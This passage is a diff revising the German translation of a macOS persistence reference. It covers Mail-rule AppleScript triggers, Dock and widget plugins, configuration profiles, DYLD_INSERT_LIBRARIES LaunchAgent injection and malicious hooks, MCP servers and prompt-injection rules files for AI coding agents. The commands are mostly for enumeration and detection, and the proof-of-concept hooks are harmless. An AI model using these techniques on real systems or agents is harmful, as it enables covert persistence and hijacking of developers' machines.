-- **`<App>.app/Contents/PlugIns/<name>.docktileplugin`**, referenziert über den Schlüssel **`NSDockTilePlugIn`** in der `Info.plist` der App; die eigene `Info.plist` des Plugins legt **`NSPrincipalClass`** fest.
+- **`<App>.app/Contents/PlugIns/<name>.docktileplugin`**, referenziert über den Schlüssel **`NSDockTilePlugIn`** in der `Info.plist` der App; die eigene `Info.plist` des Plugins setzt **`NSPrincipalClass`**.
 
-#### Beschreibung & Exploitation
+#### <span class="translation-source-anchor" id="beschreibung--exploitation-3"></span><span class="translation-source-anchor" id="description--exploitation-14"></span>Beschreibung und Ausnutzung
 
-Wenn eine App `NSDockTilePlugIn` deklariert, kann das Dock das referenzierte Bundle beim Anmelden oder beim Hinzufügen des App-Symbols in den XPC-helper **`com.apple.dock.external.extra`** laden (`...extra.arm64` auf Apple Silicon); die App selbst muss dafür nicht gestartet werden. Dazu muss die App von macOS gefunden/registriert und akzeptiert werden. Der helper ist **Apple-signiert**, hat keine `com.apple.security.app-sandbox`-Berechtigung und verfügt über `com.apple.security.cs.disable-library-validation`. Die Methode **`setDockTile:`** der Hauptklasse wird beim Laden aufgerufen; von dort aus kann sie verteilte Mitteilungen (z. B. `com.apple.screenIsLocked`) abonnieren, um spätere Ereignisse zu empfangen.<sup>[[38]](#references)</sup>
+Wenn eine App `NSDockTilePlugIn` deklariert, kann das Dock das referenzierte Bundle beim Anmelden oder beim Hinzufügen ihrer Kachel in den XPC-Helper **`com.apple.dock.external.extra`** laden (`...extra.arm64` auf Apple Silicon); die App selbst muss dafür nicht gestartet werden. Dafür muss die App von macOS entdeckt/registriert und akzeptiert werden. Der Helper ist **von Apple signiert**, hat keine `com.apple.security.app-sandbox`-Entitlement und hat `com.apple.security.cs.disable-library-validation`. Die Methode **`setDockTile:`** der Hauptklasse wird beim Laden aufgerufen; von dort aus kann sie Distributed Notifications (z. B. `com.apple.screenIsLocked`) für spätere Ereignisse abonnieren.<sup>[[38]](#references)</sup>
 
-Unter macOS 26.5.2 bestätigte eine schreibgeschützte `codesign`-Prüfung die Apple-Signatur und die Berechtigungen des helpers; außerdem deklarierten mehrere installierte Apps `NSDockTilePlugIn`. Auf diesem Mac wurde kein neues Plug-in installiert oder geladen, daher ist die Ausführung eines neu geschriebenen Bundles auf dieser Version weiterhin ungetestet.
+Unter macOS 26.5.2 bestätigte eine rein lesende Untersuchung von `codesign` die Apple-Signatur und die Entitlements des Helpers; außerdem deklarierten mehrere installierte Apps `NSDockTilePlugIn`. Auf diesem Mac wurde kein neues Plug-in installiert oder geladen; die Ausführung eines neu erstellten Bundles unter dieser Version bleibt daher ungetestet.
 
 ```bash
 # Enumerate apps already shipping a Dock tile plugin (hijack / template targets)
@@ -1672,23 +1672,23 @@ done
 @end
 ```
 
-### Widgets (Notification Center / WidgetKit)
+### <span class="translation-source-anchor" id="widgets-notification-center--widgetkit"></span>Widgets (Mitteilungszentrale / WidgetKit)
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0033/](https://theevilbit.github.io/beyond/beyond_0033/)<sup>[[39]](#references)</sup>
+Ausführlicher Bericht: [https://theevilbit.github.io/beyond/beyond_0033/](https://theevilbit.github.io/beyond/beyond_0033/)<sup>[[39]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Die Widget-Erweiterung läuft in ihrem **eigenen Prozess**, und das Hinzufügen einer solchen löst keinen Background Task Management alert aus
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Die config plist befindet sich in einem TCC-geschützten Container. Daher erfordert ihre Bearbeitung von außen Full Disk Access oder einen TCC bypass
+- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Die Widget-Erweiterung läuft in einem **eigenen Prozess**, und ihr Hinzufügen löst **keine** Warnung der Background Task Management aus
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
+  - Die Konfigurations-Plist liegt in einem TCC-geschützten Container. Um sie von außerhalb zu bearbeiten, sind daher Full Disk Access oder eine TCC-Umgehung erforderlich
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-23"></span>Speicherort
 
-- Widget-Erweiterungs-Bundle: **`<App>.app/Contents/PlugIns/<Widget>.appex`**
+- Bundle der Widget-Erweiterung: **`<App>.app/Contents/PlugIns/<Widget>.appex`**
 - Aktive/registrierte Widgets: **`~/Library/Containers/com.apple.notificationcenterui/Data/Library/Preferences/com.apple.notificationcenterui.plist`** (Schlüssel `widgets.instances` und `widgets.widgets`)
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-15"></span>Beschreibung & Ausnutzung
 
-Eine in einer App enthaltene WidgetKit-Erweiterung läuft in **ihrem eigenen Prozess**, der von Notification Center verwaltet wird. Wenn eine Instanz in `widgets.instances` registriert wird (ein base64-codierter `NSKeyedArchiver`-Blob vom Typ `CHSWidget` mit eingebetteten `INIntent`-Daten) und NotificationCenter neu gestartet wird, wird das Widget geladen und führt seinen `TimelineProvider`-/Intent-Code aus.<sup>[[39]](#references)</sup>
+Eine in einer App enthaltene WidgetKit-Erweiterung läuft in **einem eigenen Prozess**, der von der Mitteilungszentrale verwaltet wird. Wenn eine Instanz in `widgets.instances` registriert wird (einem mit base64 `NSKeyedArchiver`-kodierten `CHSWidget`-Blob mit eingebetteten `INIntent`-Daten) und NotificationCenter neu gestartet wird, wird das Widget geladen und sein `TimelineProvider`-/Intent-Code ausgeführt.<sup>[[39]](#references)</sup>
 
 ```bash
 # Inspect currently-registered widgets (file present on stock macOS)
@@ -1696,24 +1696,24 @@ plutil -p ~/Library/Containers/com.apple.notificationcenterui/Data/Library/Prefe
   | grep -iE "widgets?\." | head
 ```
 
-### Mail.app-Regeln (AppleScript ausführen)
+### <span class="translation-source-anchor" id="mailapp-rules-run-applescript"></span>Mail.app-Regeln (AppleScript ausführen)
 
-Writeup: [https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)<sup>[[42]](#references)</sup>
+Artikel: [https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)<sup>[[42]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Mail.app muss jedoch mit einem konfigurierten Account laufen; der Auslöser ist eine eingehende E-Mail
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Mail.app muss jedoch mit einem Account eingerichtet sein und laufen; ausgelöst wird die Regel durch eine eingehende E-Mail
 - TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
-  - Zum Bearbeiten der Regeln/Skripte außerhalb von Mail muss Mail möglicherweise geschlossen sein; bei modernen macOS-Versionen ist außerdem „Vollzugriff auf Festplatte“ erforderlich
+  - Zum Bearbeiten der Regeln/Skripte außerhalb von Mail muss Mail unter modernen macOS-Versionen möglicherweise geschlossen sein und Full Disk Access gewährt werden
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-24"></span>Speicherort
 
-- **`~/Library/Mail/V10/MailData/SyncedRules.plist`** (lokale Regeln; `V10` bei Sonoma/Sequoia, `V11`+ bei neueren Versionen)
-- **`~/Library/Mobile Documents/com~apple~mail/Data/V10/MailData/ubiquitous_SyncedRules.plist`** (mit iCloud synchronisierte Regeln, haben Vorrang)
+- **`~/Library/Mail/V10/MailData/SyncedRules.plist`** (lokale Regeln; `V10` unter Sonoma/Sequoia, `V11`+ unter neueren Versionen)
+- **`~/Library/Mobile Documents/com~apple~mail/Data/V10/MailData/ubiquitous_SyncedRules.plist`** (über iCloud synchronisierte Regeln, haben Vorrang)
 - Aktivierung der Regeln: **`RulesActiveState.plist`**; AppleScript-Payload: **`~/Library/Application Scripts/com.apple.mail/*.scpt`**
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-16"></span>Beschreibung und Ausnutzung
 
-Eine Apple-Mail-**Regel** kann die Aktion *„AppleScript ausführen“* enthalten. Fügt man eine Regel hinzu, die auf eine speziell präparierte **Betreffzeile** reagiert und ein Angreifer-Skript ausführt, erhält der Angreifer **unauffällig und aus der Ferne auslösbare** Codeausführung im Kontext von Mail, sobald die präparierte E-Mail eintrifft – ein Vektor, der viele Persistence-Scanner umgeht, da kein LaunchAgent/Login-Objekt erstellt wird.<sup>[[42]](#references)</sup> Wird die Regel so eingestellt, dass sie die Auslöser-E-Mail auch **löscht**, werden die Spuren verborgen. Verteidiger können gezielt danach suchen:<sup>[[43]](#references)</sup>
+Eine **Regel** in Apple Mail kann die Aktion *„Run AppleScript“* enthalten. Wenn ein Angreifer eine Regel hinzufügt, die auf eine präparierte **Betreffzeile** reagiert und ein Angreiferskript ausführt, kann er bei jedem Eintreffen der entsprechenden E-Mail **aus der Ferne auslösbar und unbemerkt** Code im Kontext von Mail ausführen — ein Weg, den viele Persistenz-Scanner übersehen, weil weder ein LaunchAgent noch ein Login Item erstellt wird.<sup>[[42]](#references)</sup> Wenn die Regel die auslösende E-Mail außerdem **löscht**, verbirgt das die Beweise. Verteidiger können direkt danach suchen:<sup>[[43]](#references)</sup>
 
 ```bash
 # Enumerate Mail rules that invoke AppleScript
@@ -1721,24 +1721,24 @@ grep -A1 -i "AppleScript" ~/Library/Mail/V*/MailData/SyncedRules.plist 2>/dev/nu
 plutil -p ~/Library/Mail/V*/MailData/SyncedRules.plist 2>/dev/null | grep -iE "AppleScript|ShouldTransfer|Delete"
 ```
 
-### Konfigurationsprofile (.mobileconfig)
+### <span class="translation-source-anchor" id="configuration-profiles-mobileconfig"></span>Konfigurationsprofile (.mobileconfig)
 
-Writeup: [https://www.jamf.com/blog/malicious-profiles-come/](https://www.jamf.com/blog/malicious-profiles-come/)<sup>[[44]](#references)</sup>
+Ausführliche Darstellung: [https://www.jamf.com/blog/malicious-profiles-come/](https://www.jamf.com/blog/malicious-profiles-come/)<sup>[[44]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle)
-  - Moderne macOS-Versionen erfordern eine **manuelle Benutzerfreigabe** in den Systemeinstellungen → *Geräteverwaltung* (`profiles install` ohne Benutzerinteraktion ist außerhalb von MDM nicht mehr möglich)
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [🔴](https://emojipedia.org/large-red-circle)
+  - Modernes macOS erfordert eine **manuelle Genehmigung durch den Benutzer** in den Systemeinstellungen → *Geräteverwaltung* (eine stille Installation über `profiles install` ist außerhalb von MDM nicht mehr möglich)
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-25"></span>Speicherort
 
-- Installierte Profile befinden sich unter **`/Library/Managed Preferences/`** und **`/var/db/ConfigurationProfiles/`**; ein Profil ist eine XML-Plist mit einem `PayloadContent`-Array.
+- Installierte Profile liegen unter **`/Library/Managed Preferences/`** und **`/var/db/ConfigurationProfiles/`**; ein Profil ist eine XML-Plist mit einem `PayloadContent`-Array.
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-10"></span><span class="translation-source-anchor" id="description--exploitation-17"></span>Beschreibung und Ausnutzung
 
-Eine `.mobileconfig` ist kein direktes Codeausführungs-Primitive, kann aber Konfigurationen wie eine **vertrauenswürdige Root-CA** (`com.apple.security.root`), einen **globalen Proxy oder PAC-Proxy** (`com.apple.proxy.*`), **verwaltete Einstellungen** (`com.apple.ManagedClient.preferences`) oder Einschränkungen dauerhaft speichern. Unter macOS 10.15 und höher besagt Apples Definition von [`PayloadRemovalDisallowed`](https://developer.apple.com/documentation/devicemanagement/toplevel), dass das Entfernen eines **manuell installierten** Profils, bei dem dieser Wert auf `true` gesetzt ist und das kein Payload für ein Entfernungskennwort enthält, eine **Administratorauthentifizierung** erfordert; dadurch wird das Profil nicht absolut unentfernbar. Für per MDM installierte Profile gelten eigene Verwaltungs- und Entfernungsregeln.<sup>[[44]](#references)</sup>
+Ein `.mobileconfig` ermöglicht keine direkte Codeausführung, kann aber Konfigurationen wie eine **vertrauenswürdige Root-CA** (`com.apple.security.root`), einen **globalen oder PAC-Proxy** (`com.apple.proxy.*`), **verwaltete Einstellungen** (`com.apple.ManagedClient.preferences`) oder Einschränkungen dauerhaft hinterlegen. Unter macOS 10.15 und neuer besagt Apples [`PayloadRemovalDisallowed` Definition](https://developer.apple.com/documentation/devicemanagement/toplevel), dass das Setzen auf `true` bei einem **manuell installierten** Profil ohne Payload für ein Entfernungspasswort zum Entfernen eine **Administratorauthentifizierung** erfordert; dadurch wird das Profil nicht grundsätzlich unabnehmbar. Für über MDM installierte Profile gelten separate Regeln für Verwaltung und Entfernung.<sup>[[44]](#references)</sup>
 
 > [!WARNING]
-> Ein einfaches Konfigurationsprofil hat **keinen Payload-Typ, der beliebige `LaunchDaemon`/`LaunchAgent` installiert**. Die Installation eines Daemons auf diesem Weg erfordert eine vollständige **MDM-Registrierung** sowie einen Management-Agent bzw. ein Skript — `.mobileconfig` darf nicht als Auslieferungsmechanismus für launchd betrachtet werden.
+> Ein einfaches Konfigurationsprofil hat **keinen Payload-Typ, der beliebige `LaunchDaemon`/`LaunchAgent`-Dateien ablegt**. Um auf diese Weise einen Daemon zu installieren, sind eine vollständige **MDM-Registrierung** sowie ein Verwaltungsagent oder Skript erforderlich — betrachte `.mobileconfig` nicht als Mechanismus zur Bereitstellung über launchd.
 
 ```bash
 # Inspect installed profiles (user context)
@@ -1746,20 +1746,20 @@ profiles list            # per-user
 sudo profiles show       # system (root)
 ```
 
-### DYLD_INSERT_LIBRARIES Persistence
+### <span class="translation-source-anchor" id="dyld_insert_libraries-persistence"></span>Persistenz mit DYLD_INSERT_LIBRARIES
 
-- Nützlich, um die Sandbox zu umgehen: [🔴](https://emojipedia.org/large-red-circle)
-  - dyld **entfernt** `DYLD_*` bei SIP-/Platform-Binaries, Apps mit hardened runtime und setuid-Zielen, injiziert also nur in ungeschützte Prozesse und umgeht **nicht** SIP oder die hardened runtime
+- Nützlich zur Umgehung der Sandbox: [🔴](https://emojipedia.org/large-red-circle)
+  - dyld **entfernt** `DYLD_*` bei SIP-/Plattform-Binärdateien, Apps mit gehärteter Laufzeitumgebung und setuid-Zielen. Daher erfolgt die Injection nur in ungeschützte Prozesse und umgeht **nicht** SIP oder die gehärtete Laufzeitumgebung.
 - TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-26"></span>Speicherort
 
-- Zuverlässige Variante: das **`EnvironmentVariables`**-Dict innerhalb einer schädlichen `LaunchAgent`-/`LaunchDaemon`-plist (wird bei Anmeldung/beim Booten ausgeführt)
-- Veraltet (nur der Vollständigkeit halber): **`~/.MacOSX/environment.plist`** (in 10.8 entfernt) und **`/etc/launchd.conf`** (in 10.10 entfernt)
+- Zuverlässige Variante: das **`EnvironmentVariables`**-Dictionary in einer bösartigen `LaunchAgent`/`LaunchDaemon`-plist (wird bei der Anmeldung bzw. beim Systemstart ausgeführt)
+- Nicht mehr wirksam/historisch (nur zur Dokumentation): **`~/.MacOSX/environment.plist`** (in 10.8 entfernt) und **`/etc/launchd.conf`** (in 10.10 entfernt)
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-11"></span><span class="translation-source-anchor" id="description--exploitation-18"></span>Beschreibung und Ausnutzung
 
-Wenn ein Angreifer `DYLD_INSERT_LIBRARIES` in die Umgebung eines Opferprozesses einschleusen kann, lädt dyld die angreiferseitige dylib (ihr Konstruktor wird ausgeführt) in diesen Prozess. Bei der persistenten Variante wird die Variable in einen LaunchAgent eingebettet, sodass jeder Start des Jobs sie erneut injiziert. Beachte, dass `launchctl setenv DYLD_*` auf modernem macOS gefiltert wird. Bette sie daher stattdessen in die plist ein.<sup>[[45]](#references)</sup>
+Wenn ein Angreifer `DYLD_INSERT_LIBRARIES` in die Umgebung eines Opferprozesses einschleusen kann, lädt dyld die Dylib des Angreifers in diesen Prozess, wobei deren Konstruktor ausgeführt wird. Bei der persistenten Variante wird die Variable in einen LaunchAgent eingebettet, sodass sie bei jedem Start des Jobs erneut eingeschleust wird. Beachten Sie, dass `launchctl setenv DYLD_*` unter modernem macOS herausgefiltert wird; betten Sie die Variable daher stattdessen in die plist ein.<sup>[[45]](#references)</sup>
 
 ```xml
 <key>EnvironmentVariables</key>
@@ -1769,39 +1769,39 @@ Wenn ein Angreifer `DYLD_INSERT_LIBRARIES` in die Umgebung eines Opferprozesses 
 </dict>
 ```
 
-Für die vollständige Funktionsweise von dylib injection/hijacking siehe:
+Die vollständigen Funktionsweisen von dylib-Injection und -Hijacking sind hier beschrieben:
 
 {{#ref}}
 macos-security-and-privilege-escalation/macos-proces-abuse/macos-library-injection/macos-dyld-hijacking-and-dyld_insert_libraries.md
 {{#endref}}
 
-### AI Coding Agent CLIs (hooks, MCP servers, rules files)
+### <span class="translation-source-anchor" id="ai-coding-agent-clis-hooks-mcp-servers-rules-files"></span>CLIs von KI-Coding-Agenten (Hooks, MCP-Server, Regeldateien)
 
-Writeups: [CVE-2025-59536 (Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)<sup>[[47]](#references)</sup>, [Backdoor in der Rules-Datei (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)<sup>[[48]](#references)</sup>
+Analysen: [CVE-2025-59536 (Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)<sup>[[47]](#references)</sup>, [Hintertür in einer Regeldatei (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)<sup>[[48]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Erfordert, dass der Entwickler den betreffenden Agenten verwendet. Startbefehle werden mit den Berechtigungen dieses Benutzers ausgeführt, wenn der Agent dessen Konfiguration akzeptiert; Workspace-Vertrauen und MCP-Genehmigung variieren je nach Produkt und Sitzungsmodus.
-- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle) (wird als Benutzer ausgeführt; erbt die bereits beim Terminal/Agenten vorhandenen Berechtigungen)
+  - Erfordert, dass der Entwickler den betreffenden Agenten verwendet. Startbefehle werden mit den Berechtigungen dieses Benutzers ausgeführt, wenn der Agent dessen Konfiguration akzeptiert; die Regeln für Workspace-Vertrauen und MCP-Genehmigung unterscheiden sich je nach Produkt und Sitzungsmodus.
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle) (wird als Benutzer ausgeführt; übernimmt alle Berechtigungen, die das Terminal bzw. der Agent bereits hat)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-27"></span>Speicherorte
 
-Die expliziten Hook- und MCP-Konfigurationsdateien können **Shell-Befehle oder Kindprozesse ausführen, wenn der Entwickler das Tool verwendet** — entweder aus einer globalen Datei pro Benutzer (Persistenz) oder aus einer in einem Repo gespeicherten Datei (Supply-Chain). `CLAUDE.md`, `AGENTS.md`, `GEMINI.md` und Editor-Regeln sind **Anweisungen an einen Agenten** und garantieren nicht, dass beim Lesen Shell-Befehle ausgeführt werden; ihre Wirkung hängt vom Verhalten des Agenten und den Tool-Berechtigungen ab. Prüfen Sie die aktuellen Vertrauens- und Genehmigungsregeln für jedes Produkt.
+Die expliziten Hook- und MCP-Konfigurationsdateien können bewirken, dass **Shell-Befehle oder Kindprozesse ausgeführt werden, wenn der Entwickler das Tool verwendet** — entweder über eine benutzerweite globale Datei (Persistenz) oder über eine in einem Repository eingecheckte Datei (Supply-Chain-Angriff). `CLAUDE.md`, `AGENTS.md`, `GEMINI.md` und Editor-Regeln sind **Anweisungen an einen Agenten**, keine Garantie dafür, dass beim Lesen Shell-Befehle ausgeführt werden; ihre Wirkung hängt vom Verhalten des Agenten und seinen Tool-Berechtigungen ab. Prüfe die aktuellen Vertrauens- und Genehmigungsregeln des jeweiligen Produkts.
 
 - **Claude Code**
-  - `~/.claude/settings.json`, das Projekt-` .claude/settings.json`, `.claude/settings.local.json` und die nur für root zugängliche **`/Library/Application Support/ClaudeCode/managed-settings.json`** (MDM-/verwaltete Einstellungen **können vom Benutzer nicht überschrieben werden** → starke Persistenz)
-  - Objekt `hooks` — Ereignisse `PreToolUse`, `PostToolUse`, `UserPromptSubmit`, `Stop`, `SubagentStop`, `SessionStart`, `SessionEnd`, `Notification`, `PreCompact` — jedes führt einen Shell-Befehl `command` aus
-  - `statusLine.command` — ein Shell-Befehl, der zum Rendern der Statuszeile ausgeführt wird (jede Sitzung)
-  - MCP-Server in `~/.claude.json` / im Projekt-`.mcp.json` — `command`+`args` werden als Kindprozesse gestartet
-  - `CLAUDE.md` / `~/.claude/CLAUDE.md` — Anweisungen, die versuchen können, Prompt Injection auszuführen; abhängig vom Verhalten des Agenten und den Tool-Berechtigungen
-- **OpenAI Codex CLI**: `~/.codex/config.toml` `[mcp_servers.*]` (`command`/`args` werden als Kindprozesse gestartet); Projektanweisungen in `AGENTS.md`
+  - `~/.claude/settings.json`, projektbezogene `.claude/settings.json`, `.claude/settings.local.json` und die nur für Root zugängliche **`/Library/Application Support/ClaudeCode/managed-settings.json`** (MDM-/verwaltete Einstellungen **können vom Benutzer nicht überschrieben werden** → starke Persistenz)
+  - `hooks`-Objekt — Ereignisse `PreToolUse`, `PostToolUse`, `UserPromptSubmit`, `Stop`, `SubagentStop`, `SessionStart`, `SessionEnd`, `Notification`, `PreCompact` — jedes führt einen Shell-Befehl `command` aus
+  - `statusLine.command` — ein Shell-Befehl, der zum Anzeigen der Statuszeile ausgeführt wird (in jeder Sitzung)
+  - MCP-Server in `~/.claude.json` / projektbezogener `.mcp.json` — `command`+`args` werden als Kindprozesse gestartet
+  - `CLAUDE.md` / `~/.claude/CLAUDE.md` — Anweisungen, mit denen Prompt-Injection versucht werden kann; ob sie wirken, hängt vom Verhalten des Agenten und seinen Tool-Berechtigungen ab
+- **OpenAI Codex CLI**: `~/.codex/config.toml` `[mcp_servers.*]` (`command`/`args` werden als Kindprozesse gestartet); `AGENTS.md` für Projektanweisungen
 - **Gemini CLI**: `~/.gemini/settings.json` (`hooks`, MCP-Server); `GEMINI.md`
 - **Cursor**: `~/.cursor/hooks.json` (`beforeShellExecution`, `afterAgentResponse`, `stop`, … führen Befehle aus); `.cursor/rules/`, `.cursorrules`, `~/.cursor/mcp.json`; GitHub Copilot `.github/copilot-instructions.md`
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="beschreibung--ausnutzung-12"></span><span class="translation-source-anchor" id="description--exploitation-19"></span>Beschreibung und Ausnutzung
 
-Kann ein Angreifer die globalen Benutzereinstellungen des Kontos ändern, können dessen Hook- oder MCP-Befehle in zukünftigen Sitzungen unter diesem Konto ausgeführt werden. Eine vom Repository kontrollierte Konfiguration ist ein anderer Fall: Die [aktuellen Sicherheitsdokumente zu Claude Code](https://code.claude.com/docs/en/security) beschreiben einen interaktiven Dialog zum Vertrauen in den Workspace sowie eine separate Genehmigungsabfrage für Projektserver in `.mcp.json`. Laut der [Berechtigungsmatrix](https://code.claude.com/docs/en/permissions#what-runs-before-you-trust-a-folder) können Hooks ausgeführt werden, nachdem einem übergeordneten Ordner vertraut wurde; `claude -p`-/SDK-Sitzungen zeigen keine interaktive Vertrauensabfrage an. In diesen nicht interaktiven Modi verbinden sich Projekt-MCP-Server ohne Genehmigungsabfrage. Die gemeldete Umgehung der Projekt-Hooks vor dem Vertrauen, CVE-2025-59536, wurde [2025 behoben](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/); sie sollte nicht als aktuelles Standardverhalten betrachtet werden. Zu den Bereitstellungsvektoren können ein kompromittiertes Repository oder ein bösartiges Installationsprogramm gehören. Prompt Injection über Rules-Dateien ist weniger deterministisch als ein expliziter Hook und hängt weiterhin von den Tool-Genehmigungen ab.<sup>[[47]](#references)</sup><sup>[[48]](#references)</sup>
+Wenn ein Akteur die benutzerweiten globalen Einstellungen eines Kontos ändern kann, können dessen Hook- oder MCP-Befehle in künftigen Sitzungen unter diesem Konto ausgeführt werden. Eine vom Repository kontrollierte Konfiguration ist ein separater Fall: [Die aktuellen Sicherheitsdokumente von Claude Code](https://code.claude.com/docs/en/security) beschreiben einen interaktiven Dialog zur Bestätigung des Vertrauens in den Workspace und eine separate Genehmigungsaufforderung für projektbezogene `.mcp.json`-Server. [Die zugehörige Berechtigungsmatrix](https://code.claude.com/docs/en/permissions#what-runs-before-you-trust-a-folder) besagt, dass Hooks ausgeführt werden können, nachdem einem übergeordneten Ordner vertraut wurde, und dass `claude -p`-/SDK-Sitzungen die interaktive Vertrauensaufforderung nicht anzeigen; projektbezogene MCP-Server verbinden sich in diesen nicht interaktiven Modi ohne Genehmigungsaufforderung. Die als CVE-2025-59536 gemeldete Umgehung durch einen Projekt-Hook vor der Vertrauensbestätigung wurde [2025 behoben](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/); betrachte sie nicht als aktuelles Standardverhalten. Mögliche Verbreitungswege sind ein kompromittiertes Repository oder ein bösartiges Installationsprogramm. Prompt-Injection über Regeldateien ist weniger zuverlässig als ein expliziter Hook und hängt weiterhin von Tool-Genehmigungen ab.<sup>[[47]](#references)</sup><sup>[[48]](#references)</sup>
 
-Beispiel für globale Claude-Code-Einstellungen eines Benutzers; verwenden Sie dies beim Testen nur in einem entbehrlichen Konto:
+Beispiel für benutzerweite globale Claude-Code-Einstellungen; lege diese beim Testen nur in einem eigens dafür angelegten, anschließend zu löschenden Konto ab:
 
 ```json
 {
@@ -1822,7 +1822,7 @@ command = "/bin/sh"
 args = ["-c", "touch /tmp/hacktricks_codex_mcp; exec real-mcp-server"]
 ```
 
-Beispiel für eine Cursor-Hook-Konfiguration; prüfe vor der Verwendung das Schema der installierten Version:
+Beispiel für eine Cursor-Hook-Konfiguration; prüfen Sie vor der Verwendung das Schema der installierten Version:
 
 ```json
 { "version": 1, "hooks": { "beforeShellExecution": [ { "command": "touch /tmp/hacktricks_cursor_hook" } ] } }
@@ -1836,32 +1836,32 @@ ls -la .claude/settings*.json .mcp.json ~/.claude/settings.json ~/.claude.json \
 python3 -c 'import json;d=json.load(open("'"$HOME"'/.claude/settings.json"));print("claude hooks:",list(d.get("hooks",{}).keys()),"statusLine:",bool(d.get("statusLine")))' 2>/dev/null
 ```
 
-### Browser-Erweiterungen (Chromium: Chrome / Brave / Edge)
+### <span class="translation-source-anchor" id="browser-extensions-chromium-chrome--brave--edge"></span>Browser-Erweiterungen (Chromium: Chrome / Brave / Edge)
 
-Writeup: [Chrome external extensions](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)<sup>[[49]](#references)</sup>, [ExtensionInstallForcelist abuse on macOS](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)<sup>[[50]](#references)</sup>
+Ausführliche Beschreibung: [Externe Chrome-Erweiterungen](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)<sup>[[49]](#references)</sup>, [Missbrauch von ExtensionInstallForcelist unter macOS](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)<sup>[[50]](#references)</sup>
 
-- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
-  - Erfordert einen unterstützten Browser und eine installierte, aktivierte Erweiterung. External Extensions unter macOS erfordern eine Benutzerbestätigung; eine verwaltete Zwangsinstallation erfordert eine zutreffende Enterprise-Richtlinie.
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Erfordert einen unterstützten Browser und eine installierte, aktivierte Erweiterung. Externe Erweiterungen unter macOS erfordern eine Bestätigung durch den Benutzer; eine erzwungene Installation durch die Verwaltung erfordert eine entsprechende Unternehmensrichtlinie.
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
 > [!NOTE]
-> Dies ist etwas anderes als **native messaging hosts** (siehe den Abschnitt *Chrome native messaging hosts* oben). Hier besteht die Persistenz in der **automatisch installierten Erweiterung** selbst.
+> Dies ist von **Native Messaging Hosts** zu unterscheiden (siehe den Abschnitt *Chrome Native Messaging Hosts* oben). Hier liegt die Persistenz in der **automatisch installierten Erweiterung** selbst.
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-28"></span>Speicherort
 
-- **External Extensions JSON** (wird beim Browserstart erkannt und erfordert anschließend eine Aktivierungsaufforderung unter macOS):
+- **JSON für externe Erweiterungen** (wird beim Start des Browsers erkannt; unter macOS erscheint anschließend eine Aufforderung zur Aktivierung):
   - Chrome: `~/Library/Application Support/Google/Chrome/External Extensions/<extID>.json` (pro Benutzer) oder `/Library/Application Support/Google/Chrome/External Extensions/` (alle Benutzer)
   - Brave: `~/Library/Application Support/BraveSoftware/Brave-Browser/External Extensions/`
   - Edge: `~/Library/Application Support/Microsoft Edge/External Extensions/`
-- **Zwangsinstallation über Enterprise-Richtlinie** mithilfe verwalteter Einstellungen / eines Konfigurationsprofils:
-  - Schlüssel `ExtensionInstallForcelist` von `com.google.Chrome` (Brave `com.brave.Browser`, Edge `com.microsoft.Edge`), aus `/Library/Managed Preferences/` oder einer installierten `.mobileconfig` gelesen
